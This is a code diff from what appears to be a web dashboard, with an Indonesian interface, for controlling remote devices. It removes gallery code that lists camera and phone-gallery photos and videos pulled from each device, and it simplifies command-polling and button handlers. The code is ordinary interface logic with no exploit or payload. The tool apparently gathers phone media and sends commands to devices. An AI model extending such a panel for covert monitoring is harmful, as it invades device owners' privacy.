-      document.getElementById('resp-body').innerHTML = `<pre class="bg-white p-3 rounded-xl text-xs text-[#1A0A0E] whitespace-pre-wrap break-words selectable font-bold">${escapeHtml(res.output || '(no output)')}</pre>`;
-      document.getElementById('resp-progress').classList.add('hidden');
-      return;
-    }
-    if (cmd && (cmd.status === 'done' || cmd.status === 'failed')) {
-      document.getElementById('resp-body').innerHTML = `<pre class="bg-white p-3 rounded-xl text-xs text-[#1A0A0E] whitespace-pre-wrap break-words selectable font-bold">Command ${cmd.status === 'done' ? 'dieksekusi' : 'gagal'} — menunggu result...</pre>`;
-    }
-  } catch (e) {}
-  activeRespTimer = setTimeout(pollResponse, 500);
-}
-function startRespPolling() { pollResponse(); }
-
+/* CONN */
 async function testConn() {
   const badge = document.getElementById('conn-fb-badge');
   const pingEl = document.getElementById('conn-ping');
@@ -2253,126 +2690,7 @@ async function testConn() {
   }
 }
 
-function classifyFolder(m) {
-  const src = String(m.source || m.type || '').toLowerCase();
-  const label = String(m.label || '').toLowerCase();
-  if (src.includes('camera') || label.includes('cam')) return 'Kamera';
-  if (src.includes('gallery') || label.includes('gal') || label.includes('dcim')) return 'Galeri HP';
-  if (m.type === 'video') return 'Video';
-  if (m.type === 'image') return 'Foto';
-  return 'Lainnya';
-}
-
-async function openGalleryFolder() {
-  if (!currentDeviceId) { toast('Pilih device dulu', 'red'); return; }
-  const vc = document.getElementById('view-control');
-  if (vc) vc.classList.add('hidden');
-  const vg = document.getElementById('view-gallery');
-  if (vg) vg.classList.remove('hidden');
-  galleryCurrentFolder = null;
-  await loadGalleryFolders();
-}
-
-async function loadGalleryFolders() {
-  if (!currentDeviceId) return;
-  showRefreshOverlay('media', 'Memuat folder galeri...');
-  try {
-    const mData = await fbGet('devices/' + currentDeviceId + '/media').catch(() => null);
-    if (mData) allMediaCache = Object.assign({}, allMediaCache, mData);
-    const arr = Object.entries(allMediaCache).map(([id, v]) => ({ id, ...v }));
-    const counts = {};
-    arr.forEach(m => {
-      const f = classifyFolder(m);
-      counts[f] = (counts[f] || 0) + 1;
-    });
-    const foldersEl = document.getElementById('gallery-folders');
-    const filesEl = document.getElementById('gallery-files');
-    const titleEl = document.getElementById('gallery-title');
-    const cntEl = document.getElementById('gallery-count');
-    if (titleEl) titleEl.textContent = 'Galeri Tersimpan';
-    if (cntEl) cntEl.textContent = arr.length + ' total file';
-    if (filesEl) filesEl.classList.add('hidden');
-    if (foldersEl) foldersEl.classList.remove('hidden');
-    if (!foldersEl) return;
-    foldersEl.innerHTML = '';
-    const names = Object.keys(counts).sort();
-    if (names.length === 0) {
-      foldersEl.innerHTML = '<div class="text-center text-xs text-[#8B1E2D] py-10 surface-light">Belum ada file tersimpan</div>';
-      hideRefreshOverlay();
-      return;
-    }
-    names.forEach(name => {
-      const card = document.createElement('div');
-      card.className = 'surface p-4 cursor-pointer flex items-center gap-3';
-      card.innerHTML = `
-        <div class="w-11 h-11 rounded-xl bg-[#F4E4E6] border border-[#C9A0A6] flex items-center justify-center text-[#A0202E]">
-          <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M22 19a2 2 0 0 1-2 2H4a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h5l2 3h9a2 2 0 0 1 2 2z"/></svg>
-        </div>
-        <div class="flex-1 min-w-0">
-          <div class="text-sm font-bold text-[#1A0A0E]">${escapeHtml(name)}</div>
-          <div class="text-xs text-[#8B1E2D] font-bold">${counts[name]} file</div>
-        </div>
-        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="#8B1E2D" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><path d="M9 18l6-6-6-6"/></svg>
-      `;
-      card.onclick = () => openGallerySubfolder(name);
-      foldersEl.appendChild(card);
-    });
-  } catch (e) {
-    toast('Galeri gagal: ' + e.message, 'red');
-  } finally {
-    hideRefreshOverlay();
-  }
-}
-
-function openGallerySubfolder(name) {
-  galleryCurrentFolder = name;
-  const arr = Object.entries(allMediaCache).map(([id, v]) => ({ id, ...v }))
-    .filter(m => classifyFolder(m) === name)
-    .sort((a, b) => (b.ts || 0) - (a.ts || 0));
-
-  const foldersEl = document.getElementById('gallery-folders');
-  const filesEl = document.getElementById('gallery-files');
-  const titleEl = document.getElementById('gallery-title');
-  const cntEl = document.getElementById('gallery-count');
-  const grid = document.getElementById('gallery-grid');
-  if (titleEl) titleEl.textContent = 'Folder: ' + name;
-  if (cntEl) cntEl.textContent = arr.length + ' file';
-  if (foldersEl) foldersEl.classList.add('hidden');
-  if (filesEl) filesEl.classList.remove('hidden');
-  if (!grid) return;
-  if (arr.length === 0) {
-    grid.innerHTML = '<div class="col-span-3 text-center text-xs text-[#8B1E2D] py-10 surface-light">Folder kosong</div>';
-    return;
-  }
-  grid.innerHTML = '';
-  arr.forEach(m => {
-    const wrap = document.createElement('div');
-    wrap.className = 'relative aspect-square rounded-xl overflow-hidden surface-light cursor-pointer';
-    if (m.type === 'image' && m.data) {
-      const img = document.createElement('img');
-      img.src = m.data.startsWith('data:') ? m.data : 'data:image/jpeg;base64,' + m.data;
-      img.className = 'w-full h-full object-cover';
-      wrap.appendChild(img);
-      wrap.onclick = () => openMediaViewer(img.src, m.mime || 'image/jpeg');
-    } else if (m.type === 'video' && m.data) {
-      const v = document.createElement('video');
-      v.src = m.data.startsWith('data:') ? m.data : ('data:video/mp4;base64,' + m.data);
-      v.className = 'w-full h-full object-cover';
-      v.muted = true;
-      wrap.appendChild(v);
-      wrap.onclick = () => openMediaViewer(v.src, m.mime || 'video/mp4');
-    } else {
-      wrap.innerHTML = '<div class="w-full h-full flex items-center justify-center text-[10px] text-[#8B1E2D] font-bold">' + escapeHtml(m.label || m.type || 'file') + '</div>';
-      wrap.onclick = () => openDocumentInViewer(m);
-    }
-    const badge = document.createElement('div');
-    badge.className = 'absolute bottom-0 left-0 right-0 bg-[#8B1E2D] text-[9px] text-white px-1.5 py-0.5 truncate font-bold';
-    badge.textContent = m.label || m.type;
-    wrap.appendChild(badge);
-    grid.appendChild(wrap);
-  });
-}
-
+/* POLLING */
 function startPolling() {
   stopPolling();
   pollTimer = setInterval(() => {
@@ -2383,6 +2701,7 @@ function stopPolling() {
   if (pollTimer) { clearInterval(pollTimer); pollTimer = null; }
 }
 
+/* BUTTON EVENTS */
 document.getElementById('btn-back').onclick = closeDevice;
 document.getElementById('btn-gallery-back').onclick = () => {
   if (galleryCurrentFolder) {
@@ -2415,21 +2734,16 @@ document.getElementById('btn-test-conn').onclick = () => {
   showRefreshOverlay('conn', 'Sedang cek koneksi...');
   testConn().finally(() => hideRefreshOverlay());
 };
-document.getElementById('modal-cancel').onclick = closeModal;
-document.getElementById('modal-send').onclick = sendModalCommand;
-document.getElementById('modal-backdrop').onclick = (e) => { if (e.target.id === 'modal-backdrop') closeModal(); };
-document.getElementById('picker-close').onclick = () => { document.getElementById('picker-backdrop').classList.add('hidden'); activePicker = null; };
-document.getElementById('picker-backdrop').onclick = (e) => { if (e.target.id === 'picker-backdrop') { document.getElementById('picker-backdrop').classList.add('hidden'); activePicker = null; } };
-document.getElementById('media-viewer-close').onclick = () => document.getElementById('media-viewer').classList.add('hidden');
-document.getElementById('media-viewer').onclick = (e) => { if (e.target.id === 'media-viewer') document.getElementById('media-viewer').classList.add('hidden'); };
-document.getElementById('resp-close').onclick = closeResponsePanel;
+document.getElementById('resp-close').onclick = () => {
+  document.getElementById('response-panel').classList.add('hidden');
+};
 
 document.querySelectorAll('#cat-chips .cat-chip').forEach(btn => {
   btn.onclick = () => {
     document.querySelectorAll('#cat-chips .cat-chip').forEach(b => b.classList.remove('active'));
     btn.classList.add('active');
     activeCategory = btn.dataset.cat;
-    renderCommandGrid();
+    renderCommandList();
   };
 });
 
